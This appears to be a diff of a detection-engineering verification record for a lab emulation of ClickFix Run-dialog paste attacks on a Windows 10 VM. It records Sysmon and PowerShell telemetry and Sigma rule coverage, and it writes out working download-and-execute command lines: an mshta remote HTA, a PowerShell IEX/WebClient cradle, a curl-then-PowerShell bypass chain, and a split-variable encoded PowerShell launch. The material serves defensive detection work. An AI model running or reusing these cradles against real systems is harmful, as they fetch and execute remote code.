@@ -1,119 +1,267 @@
 {
   "scenario": {
     "id": "clickfix-runmru-execution",
-    "name": "ClickFix RunMRU to mshta, split-variable cmd, and encoded PowerShell",
+    "name": "ClickFix RunMRU execution across remote HTA, PowerShell cradle, cmd downloader, and inline mshta scriptlet forms",
     "kind": "technique-verification",
-    "summary": "A lab-modeled Run-dialog paste execution retrieved a benign HTA, which launched a split-variable command shell and encoded PowerShell staging chain."
+    "iteration": 2,
+    "summary": "A lab trigger modeled four Run-dialog paste forms. Each produced a RunMRU EID 13 value and form-specific endpoint evidence; Form D intentionally produced no child interpreter or network signal."
   },
   "environment": {
+    "topology_ref": "NETWORK.md",
     "target": {
       "hostname": "win10inv",
       "vm_id": 120,
       "operating_system": "Windows 10",
       "build": "19045",
-      "ipv4": "192.168.1.70"
+      "ipv4": "192.168.1.70",
+      "network": "192.168.1.0/24"
     },
     "payload_host": {
       "hostname": "kali",
       "ipv4": "192.168.4.50",
       "port": 8080,
-      "purpose": "lab-internal benign payload host and sink"
+      "network": "192.168.4.0/24",
+      "purpose": "lab-internal benign payload host and callback sink"
+    },
+    "management_context": {
+      "network": "10.9.0.0/24",
+      "role": "control plane only",
+      "attack_destination": false
     },
     "baseline_snapshot": "win_verify_baseline",
-    "network_scope": {
-      "lab_networks": [
-        "192.168.1.0/24",
-        "192.168.4.0/24"
-      ],
-      "public_destinations": false
-    },
     "sensors": {
-      "sysmon": "verification-grade Sysmon (EID 1, 3, 5, 11, 12, 13, and 22 present)",
+      "sysmon": "Sysmon process, network, file, registry, and DNS telemetry (EID 1, 3, 5, 11, 12, 13, and 22 present)",
       "powershell": "Script Block Logging EID 4104 and Module Logging EID 4103",
       "security": "Security process creation EID 4688",
-      "nsm": "none; no Zeek or Suricata"
+      "nsm": "none; Zeek and Suricata were not built in the .21 lab",
+      "network_dimension": "endpoint-only Sysmon EID 3/EID 22 plus the kali application callback log",
+      "lab_capability_ref": "../../../../playbooks/lab-capabilities.md"
+    }
+  },
+  "safety": {
+    "claim": "No traffic attributable to the declared attack tools (mshta.exe, powershell.exe, cmd.exe, curl.exe) left the lab — they contacted only 192.168.4.50:8080; the only off-lab traffic was OS telemetry (svchost.exe -> a public DNS resolver DNS), which the post-run check-lab-scope.py now records in its manifest (EID3 attribution, since the .21 lab has no NSM).",
+    "attack_tool_eid3_in_supplied_telemetry": [
+      {
+        "form": "A",
+        "record_ids": [43998, 43999, 44002],
+        "images": ["mshta.exe", "powershell.exe"],
+        "destination": "192.168.4.50:8080"
+      },
+      {
+        "form": "B",
+        "record_ids": [44328, 44329],
+        "images": ["powershell.exe"],
+        "destination": "192.168.4.50:8080"
+      },
+      {
+        "form": "C",
+        "record_ids": [44669, 44670],
+        "images": ["curl.exe", "powershell.exe"],
+        "destination": "192.168.4.50:8080"
+      },
+      {
+        "form": "D",
+        "record_ids": [],
+        "images": [],
+        "destination": "none observed"
+      }
+    ],
+    "off_lab_os_telemetry": {
+      "image": "svchost.exe",
+      "destination": "a public DNS resolver",
+      "service": "DNS",
+      "attribution": "post-run check-lab-scope.py manifest using EID 3",
+      "manifest_in_supplied_package": false,
+      "present_in_clickfix_telemetry_json": false,
+      "provenance_note": "The required post-run attribution is reported honestly, but the separate manifest and its svchost EID 3 event were not supplied in this working directory and cannot be independently re-derived from the 197-event export."
     }
   },
   "tool": {
     "name": "ClickFix",
     "type": "technique",
-    "payloads": [
+    "trigger": {
+      "method": "Proxmox guest agent",
+      "command": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\\lab\\victim-run-iter2.ps1",
+      "user": "NT AUTHORITY\\SYSTEM",
+      "script_block_record_id": 783,
+      "lineage_note": "The top process in each form is parented by this PowerShell trigger, not explorer.exe. Form A mshta record 43066 explicitly records the trigger in ParentImage/ParentCommandLine."
+    },
+    "run_window_utc": {
+      "start": "2026-12-10T14:20:49Z",
+      "end": "2026-12-10T14:21:21Z"
+    },
+    "launch_actions": [
       {
-        "name": "verify.hta",
-        "location": "http://192.168.4.50:8080/verify.hta",
-        "safety": "benign lab payload"
+        "form": "A",
+        "name": "remote HTA",
+        "modeled_runmru_command": "mshta http://192.168.4.50:8080/verify.hta",
+        "runmru_target": "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\a",
+        "runmru_eid13_record_id": 43054,
+        "launch": "C:\\Windows\\System32\\mshta.exe http://192.168.4.50:8080/verify.hta",
+        "launch_record_id": 43066,
+        "observed_chain": "mshta.exe -> cmd.exe (/c set x=pow&& set y=ershell&& call %x%%y% ... -EncodedCommand JABF...) -> powershell.exe -EncodedCommand",
+        "chain_record_ids": [43066, 43165, 43176]
       },
       {
-        "name": "staged PowerShell response",
-        "location": "http://192.168.4.50:8080/stage2",
-        "safety": "benign marker-writing and lab sink payload"
+        "form": "B",
+        "name": "PowerShell download cradle",
+        "modeled_runmru_command": "powershell -NoProfile -WindowStyle Hidden -Command \"IEX (New-Object Net.WebClient).DownloadString('http://192.168.4.50:8080/cradle')\"",
+        "runmru_target": "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\b",
+        "runmru_eid13_record_id": 44035,
+        "launch": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -WindowStyle Hidden -Command \"IEX (New-Object Net.WebClient).DownloadString('http://192.168.4.50:8080/cradle')\"",
+        "launch_record_id": 44037,
+        "observed_chain": "one powershell.exe process; a conhost process is telemetry support, not a payload interpreter child"
+      },
+      {
+        "form": "C",
+        "name": "cmd downloader",
+        "modeled_runmru_command": "cmd /c curl.exe -s http://192.168.4.50:8080/cmddl -o %TEMP%\\c.ps1 & powershell.exe -ExecutionPolicy Bypass -File %TEMP%\\c.ps1",
+        "eid13_details_note": "Record 44334 renders the percent signs as %%TEMP%% in Sysmon Details.",
+        "runmru_target": "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\c",
+        "runmru_eid13_record_id": 44334,
+        "launch": "C:\\Windows\\System32\\cmd.exe /c curl.exe -s http://192.168.4.50:8080/cmddl -o %TEMP%\\c.ps1 & powershell.exe -ExecutionPolicy Bypass -File %TEMP%\\c.ps1",
+        "launch_record_id": 44336,
+        "observed_chain": "cmd.exe -> curl.exe -s http://192.168.4.50:8080/cmddl -o C:\\Windows\\TEMP\\c.ps1; cmd.exe -> powershell.exe -ExecutionPolicy Bypass -File C:\\Windows\\TEMP\\c.ps1",
+        "chain_record_ids": [44336, 44340, 44344]
+      },
+      {
+        "form": "D",
+        "name": "inline mshta vbscript scriptlet",
+        "modeled_runmru_command": "mshta vbscript:Execute(\"CreateObject(\"\"Scripting.FileSystemObject\"\").CreateTextFile(\"\"C:\\Users\\Public\\clickfix-marker-D.txt\"\",True).WriteLine(\"\"lab-mshta-inline-noChild\"\") : window.close\")",
+        "runmru_target": "HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\d",
+        "runmru_eid13_record_id": 44671,
+        "launch": "C:\\Windows\\System32\\mshta.exe vbscript:Execute(\"CreateObject(\"\"Scripting.FileSystemObject\"\").CreateTextFile(\"\"C:\\Users\\Public\\clickfix-marker-D.txt\"\",True).WriteLine(\"\"lab-mshta-inline-noChild\"\") : window.close\")",
+        "launch_record_id": 44673,
+        "observed_chain": "single mshta.exe process; no child interpreter observed",
+        "network": "none observed",
+        "file_record_id": 44684
       }
-    ],
-    "operator_actions": [
-      "Hosted verify.hta, the staged PowerShell response, and sink endpoints on kali at 192.168.4.50:8080.",
-      "Used the Proxmox guest agent to run C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\\lab\\victim-run.ps1 as NT AUTHORITY\\SYSTEM on win10inv.",
-      "The trigger script wrote RunMRU value a and MRUList, started C:\\Windows\\System32\\mshta.exe with the verify.hta URL, waited 14 seconds, and checked the two benign marker files."
-    ],
-    "run_window_utc": {
-      "start": "2026-12-10T12:38:52Z",
-      "end": "2026-12-10T12:39:07Z"
-    }
+    ]
   },
+  "benign_payloads": [
+    {
+      "name": "verify.hta",
+      "ref": "evidence/payloads/verify.hta",
+      "sha256": "dd2e8246c643f439d270510877ce3f20467cee2e49dd159914a64b5cdab559b1",
+      "purpose": "Form A remote HTA",
+      "present_in_supplied_working_copy": false
+    },
+    {
+      "name": "server.py",
+      "ref": "evidence/payloads/server.py",
+      "sha256": "4bb6b7b0071f3ff71613f9cbfa161500ef3d0fa057ede2b4d7e9c022a85cf870",
+      "purpose": "benign kali HTTP payload and callback service",
+      "present_in_supplied_working_copy": false
+    },
+    {
+      "name": "stage1-decoded.ps1",
+      "ref": "evidence/payloads/stage1-decoded.ps1",
+      "sha256": "755f8f5e1a54785247bf72cb451576b8d19fe5fd9f67bd8beae6d67b0b94c9ee",
+      "purpose": "decoded benign Form A PowerShell stage",
+      "present_in_supplied_working_copy": false
+    }
+  ],
+  "payload_hash_manifest": "evidence/SHA256SUMS.txt",
   "observed_techniques": [
     {
       "attack_id": "T1204.002",
       "name": "User Execution / malicious-paste step (track mapping)",
-      "exercise": "The SYSTEM trigger modeled the Run-dialog paste-and-enter action by writing the command into RunMRU and starting mshta; no human GUI paste was performed."
+      "forms": ["A", "B", "C", "D"],
+      "exercise": "The track maps the malicious-paste user-execution step here. The trigger modeled paste-and-enter by writing each command to RunMRU and launching it; no human GUI paste occurred."
     },
     {
       "attack_id": "T1218.005",
-      "name": "MSHTA",
-      "exercise": "mshta retrieved and ran a remote lab HTA, then spawned cmd.exe."
+      "name": "System Binary Proxy Execution: Mshta",
+      "forms": ["A", "D"],
+      "exercise": "Form A used mshta for a remote HTA and Form D used an inline vbscript scriptlet inside mshta."
     },
     {
       "attack_id": "T1059.001",
-      "name": "PowerShell",
-      "exercise": "cmd reconstructed the interpreter name from split variables and launched a hidden EncodedCommand that retrieved and invoked a second benign stage."
+      "name": "Command and Scripting Interpreter: PowerShell",
+      "forms": ["A", "B", "C"],
+      "exercise": "Form A launched an encoded stage, Form B executed an IEX/WebClient download cradle, and Form C ran the downloaded c.ps1 with -File."
+    },
+    {
+      "attack_id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "forms": ["C"],
+      "exercise": "curl retrieved /cmddl to C:\\Windows\\TEMP\\c.ps1 before PowerShell executed the file."
     }
   ],
   "observed_signals": [
     {
       "dimension": "registry",
-      "signal": "Sysmon EID 13 set HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\a to mshta http://192.168.4.50:8080/verify.hta\\1 and set MRUList to a."
+      "per_form": {
+        "A": "RunMRU a EID 13 record 43054: mshta remote HTA command.",
+        "B": "RunMRU b EID 13 record 44035: PowerShell IEX/New-Object/Net.WebClient/DownloadString cradle.",
+        "C": "RunMRU c EID 13 record 44334: cmd, curl URL/output, and PowerShell -File command.",
+        "D": "RunMRU d EID 13 record 44671: mshta inline vbscript Execute/CreateTextFile command."
+      }
     },
     {
       "dimension": "process",
-      "signal": "Sysmon EID 1 and Security EID 4688 recorded mshta.exe -> cmd.exe with set x=pow, set y=ershell, CALL expansion, and EncodedCommand -> powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand."
+      "per_form": {
+        "A": "Sysmon EID 1 records 43066/43165/43176 and Security 4688 records 29461/29463/29465 show mshta -> cmd -> PowerShell. The top mshta parent is the PowerShell guest-agent trigger, not Explorer.",
+        "B": "Sysmon record 44037 and Security record 29471 show the single PowerShell cradle process.",
+        "C": "Sysmon records 44336/44340/44344 and Security records 29474/29476/29477 show cmd -> curl and cmd -> PowerShell -File.",
+        "D": "Sysmon record 44673 and Security record 29479 show one mshta process. No EID 1 event uses its ProcessGuid {4ae70915-b55b-6b1a-a200-000000000600} as ParentProcessGuid; no child process was observed."
+      }
     },
     {
       "dimension": "network",
-      "signal": "Network dimension: endpoint EID 3/22 only, no NSM. Sysmon recorded mshta and PowerShell connections from 192.168.1.70 to lab-internal 192.168.4.50:8080 and a PowerShell DNS query for clickfix-stage3.lab; no HTTP headers or User-Agent were collected."
+      "per_form": {
+        "A": "Endpoint-only EID 3 records 43998/43999/44002 show mshta and PowerShell reaching 192.168.4.50:8080. EID 22 record 44003 shows PowerShell querying clickfix-stage3.lab with status 9003.",
+        "B": "Endpoint-only EID 3 records 44328/44329 show the cradle PowerShell process reaching 192.168.4.50:8080 twice.",
+        "C": "Endpoint-only EID 3 record 44669 attributes the /cmddl connection to curl and 44670 attributes the /doneC connection to PowerShell; both reached 192.168.4.50:8080.",
+        "D": "None observed: no EID 3 or EID 22 event has Form D's mshta ProcessGuid."
+      },
+      "nsm": "none; this dimension does not claim packet, Zeek, Suricata, HTTP-header, or network User-Agent evidence"
     },
     {
       "dimension": "powershell",
-      "signal": "PowerShell EID 4104 decoded the trigger, encoded stage, and returned stage; EID 4103 logged parameter bindings including the RunMRU value, verify.hta URL, marker paths, and stage2 URI."
+      "per_form": {
+        "A": "EID 4104 record 792 decodes the encoded first stage and record 795 records the returned benign stage.",
+        "B": "EID 4104 record 849 records the IEX/WebClient cradle and record 851 records the returned benign stage.",
+        "C": "EID 4104 record 864 records C:\\Windows\\TEMP\\c.ps1 and its benign marker/callback actions.",
+        "D": "None observed for the payload: Form D executes inside mshta and launches no PowerShell child. Trigger-script PowerShell logging is control-plane evidence, not a Form D payload signal."
+      }
     },
     {
       "dimension": "file",
-      "signal": "Sysmon EID 11 recorded the cached verify[1].hta and the benign clickfix-marker-1.txt and clickfix-marker-2.txt files."
+      "per_form": {
+        "A": "EID 11 record 43160 is the cached verify[1].hta; records 43358/43444 are benign markers 1 and 2.",
+        "B": "EID 11 record 44300 is clickfix-marker-B.txt.",
+        "C": "EID 11 record 44341 is C:\\Windows\\Temp\\c.ps1 written by curl; record 44521 is clickfix-marker-C.txt.",
+        "D": "EID 11 record 44684 is clickfix-marker-D.txt, attributed directly to the Form D mshta ProcessGuid."
+      }
     }
   ],
   "evidence": [
     {
       "ref": "evidence/clickfix-telemetry.json",
       "format": "JSON array of normalized Windows events",
-      "event_count": 128,
+      "event_count": 197,
       "time_range_utc": {
-        "first": "2026-12-10T12:38:52.9875946Z",
-        "last": "2026-12-10T12:39:07.1324744Z"
+        "first": "2026-12-10T14:20:46.2165164Z",
+        "last": "2026-12-10T14:21:21.8328599Z"
       },
+      "scope_note": "The export begins with preflight events before the declared four-form run window."
+    },
+    {
+      "ref": "evidence/kali-callback.log",
+      "format": "operator-side HTTP callback log",
       "shows": [
-        "RunMRU value and MRUList writes in Sysmon EID 13",
-        "mshta -> cmd(split variables) -> PowerShell EncodedCommand lineage in Sysmon EID 1 and Security EID 4688",
-        "endpoint connections and DNS in Sysmon EID 3 and 22",
-        "decoded PowerShell stages and module activity in EID 4104 and 4103",
-        "cached HTA and two benign marker files in Sysmon EID 11"
+        "Form A victim requests /verify.hta, /stage2, and /done at 14:20:51Z-14:20:52Z",
+        "Form B victim requests /cradle and /doneB at 14:21:01Z",
+        "Form C victim requests /cmddl and /doneC at 14:21:09Z",
+        "No Form D callback because that form has no network behavior"
       ]
+    },
+    {
+      "ref": "evidence/SHA256SUMS.txt",
+      "format": "SHA-256 manifest",
+      "shows": ["verify.hta", "server.py", "stage1-decoded.ps1"],
+      "rehash_status": "not independently recomputed because evidence/payloads/ is absent from the supplied working copy"
     }
   ],
   "sigma": [
@@ -121,55 +269,111 @@
       "ref": "sigma/registry_set_clickfix_runmru_download.yml",
       "tier": "primary",
       "status": "experimental",
-      "telemetry_result": "observed match",
+      "forms_matched": ["A", "B", "C", "D"],
+      "matching_record_ids": [43054, 44035, 44334, 44671],
+      "telemetry_result": "observed match on every non-MRUList RunMRU value",
       "provisional_precision": {
         "fp_likelihood": "low",
         "recommended_role": "alert",
         "level": "high",
-        "basis": "Manual Run-dialog use of downloader or interpreter commands should be rare, but legitimate administrative paste-and-run activity and programmatic RunMRU writes remain possible."
+        "basis": "Manual Run-dialog use of downloader, interpreter, remote-URL, or inline-scriptlet commands should be rare, but legitimate administrative paste-and-run and programmatic RunMRU writes can match."
       }
     },
     {
       "ref": "sigma/proc_creation_mshta_spawns_shell.yml",
       "tier": "supporting",
       "status": "experimental",
-      "telemetry_result": "observed match",
+      "forms_matched": ["A"],
+      "matching_record_ids": [43165],
+      "forms_not_matched": {
+        "D": "Demonstrated blind spot: inline vbscript wrote a file within mshta and spawned no interpreter child."
+      },
       "provisional_precision": {
         "fp_likelihood": "medium",
         "recommended_role": "hunt",
         "level": "medium",
-        "basis": "mshta spawning an interpreter is abnormal, but legitimate legacy HTA automation can use the same lineage."
+        "basis": "An mshta interpreter child is abnormal, but legacy HTA automation can use the same lineage."
       }
     },
     {
       "ref": "sigma/proc_creation_runmru_split_var_encoded_powershell.yml",
       "tier": "supporting",
       "status": "experimental",
-      "telemetry_result": "observed match",
+      "forms_matched": ["A"],
+      "matching_record_ids": [43165],
       "provisional_precision": {
         "fp_likelihood": "medium",
         "recommended_role": "hunt",
         "level": "medium",
-        "basis": "The three-part obfuscation conjunction is specific but may occur in authorized security testing or unusual batch wrappers."
+        "basis": "The set/call-percent/EncodedCommand conjunction is specific but may occur in authorized testing or unusual batch wrappers."
+      }
+    },
+    {
+      "ref": "sigma/proc_creation_cmd_child_http_download_to_file.yml",
+      "tier": "supporting",
+      "status": "experimental",
+      "forms_matched": ["C"],
+      "matching_record_ids": [44340],
+      "coverage_bar": "Adds behavior-based T1105 support for a cmd child with a remote URL and file-output argument without requiring curl.exe, certutil.exe, or bitsadmin.exe as the image name.",
+      "provisional_precision": {
+        "fp_likelihood": "medium",
+        "recommended_role": "hunt",
+        "level": "medium",
+        "basis": "Legitimate build, deployment, and administrator batch jobs may also fetch remote artifacts to disk."
       }
     }
   ],
   "upstream": [
     {
-      "source": "SigmaHQ/sigma master",
-      "rule_pattern": "proc_creation_win_mshta_http_*",
-      "coverage": "generic mshta.exe command line containing an HTTP(S) URL",
+      "source": "SigmaHQ/sigma",
+      "rule_family": "generic mshta with HTTP(S) URL",
+      "forms": ["A"],
       "disposition": "adopt-and-measure",
       "local_duplicate_authored": false,
-      "verification_note": "The generic behavior was observed in local Sysmon EID 1, but upstream rule content was not fetched or tested during this offline authoring pass."
+      "verification_note": "The behavior is present in record 43066. Upstream content was not fetched or tested during this offline pass."
+    },
+    {
+      "source": "SigmaHQ/sigma",
+      "rule_family": "PowerShell IEX/WebClient web download cradle",
+      "forms": ["B"],
+      "disposition": "adopt-and-measure",
+      "local_duplicate_authored": false,
+      "verification_note": "The behavior is present in records 44037 and 849. Upstream content was not fetched or tested during this offline pass."
+    },
+    {
+      "source": "SigmaHQ/sigma",
+      "rule_family": "tool-specific curl/certutil downloaders",
+      "forms": ["C"],
+      "disposition": "adopt-and-measure alongside the local behavior rule",
+      "local_duplicate_authored": false,
+      "verification_note": "The local rule clears a different bar by omitting the downloader image name; upstream content was not fetched or tested during this offline pass."
+    }
+  ],
+  "future_scenarios": [
+    {
+      "name": "FileFix Explorer address-bar paste",
+      "status": "LAB-CAPABILITY / future",
+      "reason": "It produces no RunMRU artifact, so the primary rule is structurally blind and a different provenance signal is required."
+    },
+    {
+      "name": "genuine interactive Run-dialog paste",
+      "status": "LAB-CAPABILITY / future",
+      "reason": "The guest-agent trigger produced PowerShell-parented launches and HKU\\.DEFAULT RunMRU. A desktop test is needed for explorer.exe parentage and HKU\\<SID>; the present EID 13 values independently establish only the modeled RunMRU artifact."
+    },
+    {
+      "name": "WebDAV/UNC map variant",
+      "status": "LAB-CAPABILITY / future",
+      "reason": "No UNC share or WebDAV service was stood up during this run."
     }
   ],
   "limitations": [
-    "One positive lab run only; provisional precision has not yet been measured against the clean corpus.",
-    "No NSM was available, so HTTP headers, mshta MSIE/Trident User-Agent, and packet-level URL features are not grounded in this evidence.",
-    "The Proxmox guest-agent trigger made PowerShell, not explorer.exe, the outer parent of mshta.",
-    "The trigger ran as SYSTEM and programmatically wrote HKU\\.DEFAULT RunMRU; a normal interactive run should use HKU\\<SID>, and this run does not prove a human paste action."
+    "Positive evidence only; provisional precision has not been measured against a clean corpus.",
+    "No NSM was available, so packet, Zeek, Suricata, HTTP-header, and network User-Agent claims are out of scope.",
+    "The guest-agent PowerShell trigger, rather than explorer.exe, is the parent of each top process; the modeled values are under HKU\\.DEFAULT.",
+    "RunMRU EID 13 establishes the registry provenance artifact but does not prove that a human pasted or executed the command.",
+    "The post-run svchost-to-a public DNS resolver scope-manifest event is not present in the supplied 197-event JSON and the separate manifest was not supplied.",
+    "The three files referenced under evidence/payloads/ are absent from the supplied working copy; only their SHA256SUMS.txt entries are available."
   ],
-  "verified_at": "2026-12-10T12:39:07Z",
+  "verified_at": "2026-12-10T14:21:21Z",
   "verifier": "Codex (analyst21)"
 }
